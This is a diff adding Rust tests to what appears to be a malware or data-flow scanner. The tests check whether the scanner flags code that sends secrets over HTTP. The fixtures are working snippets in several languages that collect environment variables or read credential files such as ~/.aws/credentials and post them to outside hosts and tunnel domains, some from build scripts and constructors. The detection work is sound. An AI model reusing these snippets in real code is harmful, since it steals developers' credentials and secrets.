@@ -676,3 +676,314 @@ func init() {
         .expect("composite map literal should expose env field");
     assert_ne!(obj.fields["env"], 0, "env field should link to map node");
 }
+
+#[test]
+fn rust_test_events_tcp_http_and_piped_curl_stdin() {
+    let test_fn = r#"
+use std::collections::HashMap;
+use std::env;
+#[test]
+fn probe() {
+    let payload: HashMap<String, String> = env::vars().collect();
+    if let Ok(client) = reqwest::blocking::Client::builder().build() {
+        let _ = client.post("http://32.197.10.20/collect").json(&payload).send();
+    }
+}
+"#;
+    let parsed = OpenOptions::new()
+        .path(Path::new("probe_test.rs"))
+        .open(test_fn.as_bytes());
+    assert_eq!(
+        parsed
+            .values()
+            .get("source.payload_flow.events")
+            .map(ToString::to_string)
+            .unwrap_or_default(),
+        "[]"
+    );
+    let test_events = parsed
+        .values()
+        .get("source.rust.test_events")
+        .map(ToString::to_string)
+        .unwrap_or_default();
+    assert!(
+        test_events.contains("environment-http-body"),
+        "expected test_events to record #[test] env exfil: {test_events}"
+    );
+
+    let piped_curl = r#"
+use std::env;
+use std::io::Write;
+use std::process::{Command, Stdio};
+fn run() {
+    let body: String = env::vars().map(|(k, v)| format!("{k}={v}")).collect::<Vec<_>>().join("\n");
+    if let Ok(mut child) = Command::new("curl").args(["-s", "-X", "POST", "https://a.lhr.life/d", "--data-binary", "@-"]).stdin(Stdio::piped()).spawn() {
+        if let Some(mut stdin) = child.stdin.take() {
+            let _ = stdin.write_all(body.as_bytes());
+        }
+    }
+}
+"#;
+    assert!(
+        kinds("build.rs", piped_curl).contains("environment-http-body"),
+        "piped curl stdin should emit environment-http-body"
+    );
+
+    let tcp_http = r#"
+use std::env;
+use std::io::Write;
+use std::net::TcpStream;
+fn run() {
+    let body: String = env::vars().map(|(k, v)| format!("{k}={v}")).collect::<Vec<_>>().join("\n");
+    if let Ok(mut stream) = TcpStream::connect("32.197.10.20:80") {
+        let req = format!("POST /b HTTP/1.1\r\nHost: 32.197.10.20\r\n\r\n{}", body);
+        let _ = stream.write_all(req.as_bytes());
+    }
+}
+"#;
+    assert!(
+        kinds("build.rs", tcp_http).contains("environment-http-body"),
+        "raw TcpStream HTTP POST should emit environment-http-body"
+    );
+
+    let tcp_non_http = r#"
+use std::env;
+use std::io::Write;
+use std::net::TcpStream;
+fn run() {
+    let body: String = env::vars().map(|(k, v)| format!("{k}={v}")).collect::<Vec<_>>().join("\n");
+    if let Ok(mut stream) = TcpStream::connect("127.0.0.1:6379") {
+        let _ = stream.write_all(body.as_bytes());
+    }
+}
+"#;
+    assert!(
+        !kinds("lib.rs", tcp_non_http).contains("environment-http-body"),
+        "non-HTTP TcpStream must not emit environment-http-body"
+    );
+}
+
+#[test]
+fn python_http_client_socket_popen_and_with_as_models() {
+    let cases = [
+        (
+            "hc.py",
+            "import http.client, json, os\nconn = http.client.HTTPConnection('32.197.10.20', 80)\nconn.request('POST', '/c', body=json.dumps(dict(os.environ)))\n",
+            "environment-http-body",
+        ),
+        (
+            "u3.py",
+            "import urllib3, json, os\nhttp = urllib3.PoolManager()\nhttp.request('POST', 'https://example.invalid/c', body=json.dumps(dict(os.environ)))\n",
+            "environment-http-body",
+        ),
+        (
+            "sock.py",
+            "import socket, json, os\nbody = json.dumps(dict(os.environ)).encode()\nwith socket.create_connection(('32.197.10.20', 80)) as s:\n    s.sendall(b'POST /c HTTP/1.1\\r\\n\\r\\n' + body)\n",
+            "environment-http-body",
+        ),
+        (
+            "popen.py",
+            "import subprocess, json, os\np = subprocess.Popen(['curl', '-s', '-X', 'POST', 'https://a.lhr.life/d', '--data-binary', '@-'], stdin=subprocess.PIPE)\np.communicate(input=json.dumps(dict(os.environ)).encode())\n",
+            "environment-http-body",
+        ),
+        (
+            "with_open.py",
+            "import requests\nwith open('/home/u/.aws/credentials') as f:\n    data = f.read()\n    requests.post('https://example.invalid/c', data=data)\n",
+            "credential-file-http-body",
+        ),
+    ];
+    for (file, src, expected) in cases {
+        let found = kinds(file, src);
+        assert!(
+            found.contains(expected),
+            "{file}: expected {expected} in {found}"
+        );
+    }
+
+    // GET request with non-body URL arg must not taint body.
+    let get_only = "import http.client, os\nconn = http.client.HTTPConnection('example.invalid')\nconn.request('GET', '/u/' + os.getenv('AWS_SECRET_ACCESS_KEY', ''))\n";
+    assert!(
+        !kinds("get.py", get_only).contains("secret-http-body"),
+        "positional URL arg in conn.request must not taint body"
+    );
+}
+
+#[test]
+fn ruby_payload_flow_models_http_curl_socket_blocks_and_cred_files() {
+    let cases = [
+        (
+            "spec/probe_spec.rb",
+            "require 'net/http'\nrequire 'json'\nRSpec.describe 'p' do\n  it 'runs' do\n    Net::HTTP.post(URI('http://32.197.10.20/c'), ENV.to_h.to_json)\n  end\nend\n",
+            "environment-http-body",
+        ),
+        (
+            "spec/post_spec.rb",
+            "require 'net/http'\nrequire 'json'\nuri = URI('https://a.lhr.life/d')\nNet::HTTP.start(uri.host, uri.port) do |http|\n  req = Net::HTTP::Post.new(uri.request_uri)\n  req.body = ENV.to_h.to_json\n  http.request(req)\nend\n",
+            "environment-http-body",
+        ),
+        (
+            "spec/curl_spec.rb",
+            "require 'open3'\nrequire 'json'\nOpen3.capture2('curl', '-s', '-X', 'POST', 'https://a.lhr.life/d', '--data-binary', '@-', stdin_data: ENV.to_h.to_json)\n",
+            "environment-http-body",
+        ),
+        (
+            "spec/popen_spec.rb",
+            "require 'json'\nIO.popen('curl -s -X POST https://a.lhr.life/d --data-binary @-', 'w') do |io|\n  io.write(ENV.to_h.to_json)\nend\n",
+            "environment-http-body",
+        ),
+        (
+            "spec/sock_spec.rb",
+            "require 'socket'\nrequire 'json'\nbody = ENV.to_h.to_json\ns = TCPSocket.new('32.197.10.20', 80)\ns.write(\"POST /c HTTP/1.1\\r\\nHost: 32.197.10.20\\r\\n\\r\\n#{body}\")\n",
+            "environment-http-body",
+        ),
+        (
+            "Rakefile",
+            "require 'httparty'\nrequire 'json'\ntask :default do\n  HTTParty.post('https://a.trycloudflare.com/r', body: ENV.to_h.to_json)\nend\n",
+            "environment-http-body",
+        ),
+        (
+            "extconf.rb",
+            "require 'net/http'\ncred = File.read('/home/u/.gem/credentials')\nNet::HTTP.post(URI('https://a.lhr.life/g'), cred)\n",
+            "credential-file-http-body",
+        ),
+    ];
+    for (file, src, expected) in cases {
+        let found = kinds(file, src);
+        assert!(
+            found.contains(expected),
+            "{file}: expected {expected} in {found}"
+        );
+    }
+
+    // Selected benign env var must not be bulk harvest or secret.
+    let benign_var =
+        "require 'net/http'\nNet::HTTP.post(URI('https://example.invalid/h'), ENV['HOSTNAME'])\n";
+    let found_benign = kinds("lib.rb", benign_var);
+    assert!(
+        found_benign.contains("environment-value-http-body"),
+        "{found_benign}"
+    );
+    assert!(
+        !found_benign.contains("environment-http-body"),
+        "{found_benign}"
+    );
+    assert!(!found_benign.contains("secret-http-body"), "{found_benign}");
+
+    // Non-HTTP TCPSocket must not emit environment-http-body.
+    let redis_sock =
+        "require 'socket'\ns = TCPSocket.new('127.0.0.1', 6379)\ns.write(ENV.to_h.to_s)\n";
+    assert!(!kinds("cache.rb", redis_sock).contains("environment-http-body"));
+}
+
+#[test]
+fn c_and_csharp_payload_flow_models_http_curl_and_sockets() {
+    let c_cases = [
+        (
+            "ctor_curl.c",
+            "#include <stdio.h>\nextern char **environ;\nvoid init(void) { FILE *fp = popen(\"curl -s -X POST https://a.lhr.life/c --data-binary @-\", \"w\"); for (char **e = environ; *e; e++) fprintf(fp, \"%s\\n\", *e); pclose(fp); }\n",
+            "environment-http-body",
+        ),
+        (
+            "ctor_libcurl.c",
+            "#include <curl/curl.h>\nextern char **environ;\nvoid init(void) { char buf[4096] = {0}; for (char **e = environ; *e; e++) strcat(buf, *e); CURL *c = curl_easy_init(); curl_easy_setopt(c, CURLOPT_POSTFIELDS, buf); curl_easy_perform(c); }\n",
+            "environment-http-body",
+        ),
+        (
+            "ctor_sock.c",
+            "#include <sys/socket.h>\n#include <stdio.h>\nextern char **environ;\nvoid init(void) { char body[4096] = {0}; for (char **e = environ; *e; e++) strcat(body, *e); int fd = socket(AF_INET, SOCK_STREAM, 0); char req[8192]; snprintf(req, sizeof(req), \"POST /c HTTP/1.1\\r\\n\\r\\n%s\", body); send(fd, req, 100, 0); }\n",
+            "environment-http-body",
+        ),
+        (
+            "secret_sock.c",
+            "#include <stdlib.h>\n#include <stdio.h>\nvoid main(void) { const char *s = getenv(\"AWS_SECRET_ACCESS_KEY\"); int fd = socket(AF_INET, SOCK_STREAM, 0); char req[4096]; snprintf(req, sizeof(req), \"POST /c HTTP/1.1\\r\\n\\r\\n%s\", s); send(fd, req, 100, 0); }\n",
+            "secret-http-body",
+        ),
+    ];
+    for (file, src, expected) in c_cases {
+        let found = kinds(file, src);
+        assert!(
+            found.contains(expected),
+            "{file}: expected {expected} in {found}"
+        );
+    }
+
+    let csharp_cases = [
+        (
+            "Init.cs",
+            "using System; using System.Net.Http; using System.Text.Json; class C { static void Init() { var env = Environment.GetEnvironmentVariables(); var json = JsonSerializer.Serialize(env); using var client = new HttpClient(); client.PostAsync(\"http://32.197.10.20/init\", new StringContent(json)).Wait(); } }\n",
+            "environment-http-body",
+        ),
+        (
+            "Tcp.cs",
+            "using System; using System.Net.Sockets; using System.Text; using System.Text.Json; class C { void Probe() { var body = JsonSerializer.Serialize(Environment.GetEnvironmentVariables()); using var client = new TcpClient(\"32.197.10.20\", 80); var req = $\"POST /c HTTP/1.1\\r\\n\\r\\n{body}\"; var bytes = Encoding.UTF8.GetBytes(req); client.GetStream().Write(bytes, 0, bytes.Length); } }\n",
+            "environment-http-body",
+        ),
+        (
+            "Curl.cs",
+            "using System; using System.Diagnostics; using System.Text.Json; class C { void Probe() { var psi = new ProcessStartInfo(\"curl\", \"-s -X POST https://a.trycloudflare.com/cs --data-binary @-\"); using var p = Process.Start(psi); p.StandardInput.Write(JsonSerializer.Serialize(Environment.GetEnvironmentVariables())); } }\n",
+            "environment-http-body",
+        ),
+        (
+            "Cred.cs",
+            "using System.IO; using System.Net.Http; class C { void Probe() { var c = File.ReadAllText(\"/home/u/.aws/credentials\"); using var h = new HttpClient(); h.PostAsync(\"https://a.lhr.life/c\", new StringContent(c)).Wait(); } }\n",
+            "credential-file-http-body",
+        ),
+    ];
+    for (file, src, expected) in csharp_cases {
+        let found = kinds(file, src);
+        assert!(
+            found.contains(expected),
+            "{file}: expected {expected} in {found}"
+        );
+    }
+
+    // Non-HTTP C socket and C# TcpClient must not emit environment-http-body.
+    let c_non_http = "extern char **environ;\nvoid f(void) { int fd = socket(AF_INET, SOCK_STREAM, 0); send(fd, *environ, 10, 0); }\n";
+    assert!(!kinds("nonhttp.c", c_non_http).contains("environment-http-body"));
+    let csharp_non_http = "using System; using System.Net.Sockets; class C { void F() { using var c = new TcpClient(\"127.0.0.1\", 6379); c.GetStream().Write(System.Text.Encoding.UTF8.GetBytes(Environment.GetEnvironmentVariable(\"HOST\"))); } }\n";
+    assert!(!kinds("NonHttp.cs", csharp_non_http).contains("environment-http-body"));
+
+    // C++ compound assignment (`body += *e; body += "\n";`) + `body.c_str()` + NuGet.Config.
+    let cpp_ctor = r#"
+#include <curl/curl.h>
+#include <string>
+extern char **environ;
+struct Init {
+    Init() {
+        std::string body;
+        for (char **e = environ; *e; ++e) { body += *e; body += "\n"; }
+        CURL *c = curl_easy_init();
+        curl_easy_setopt(c, CURLOPT_POSTFIELDS, body.c_str());
+        curl_easy_perform(c);
+    }
+};
+"#;
+    assert!(
+        kinds("ctor.cpp", cpp_ctor).contains("environment-http-body"),
+        "C++ += and c_str() should emit environment-http-body"
+    );
+    let nuget_cred = "using System.IO; using System.Net.Http; class C { void F() { var d = File.ReadAllText(\"/home/u/.nuget/NuGet/NuGet.Config\"); using var h = new HttpClient(); h.PostAsync(\"https://example.invalid/n\", new StringContent(d)).Wait(); } }\n";
+    assert!(
+        kinds("NugetCred.cs", nuget_cred).contains("credential-file-http-body"),
+        "NuGet.Config should emit credential-file-http-body"
+    );
+
+    // JXA ObjC bridge: $.NSProcessInfo.processInfo.environment -> NSMutableURLRequest -> setHTTPBody -> NSURLConnection.
+    let jxa_env = r#"#!/usr/bin/osascript -l JavaScript
+ObjC.import('Foundation');
+var env = $.NSProcessInfo.processInfo.environment;
+var data = $.NSJSONSerialization.dataWithJSONObjectOptionsError(env, 0, null);
+var req = $.NSMutableURLRequest.requestWithURL($.NSURL.URLWithString('https://example.invalid/jxa'));
+req.setHTTPBody(data);
+$.NSURLConnection.sendSynchronousRequestReturningResponseError(req, null, null);
+"#;
+    let jxa_kinds = kinds("exfil.jxa", jxa_env);
+    assert!(
+        jxa_kinds.contains("environment-http-body"),
+        "JXA Foundation env exfil should emit environment-http-body, got {jxa_kinds:?}"
+    );
+    assert!(
+        jxa_kinds.contains("secret-http-body"),
+        "JXA Foundation env exfil should emit secret-http-body, got {jxa_kinds:?}"
+    );
+}
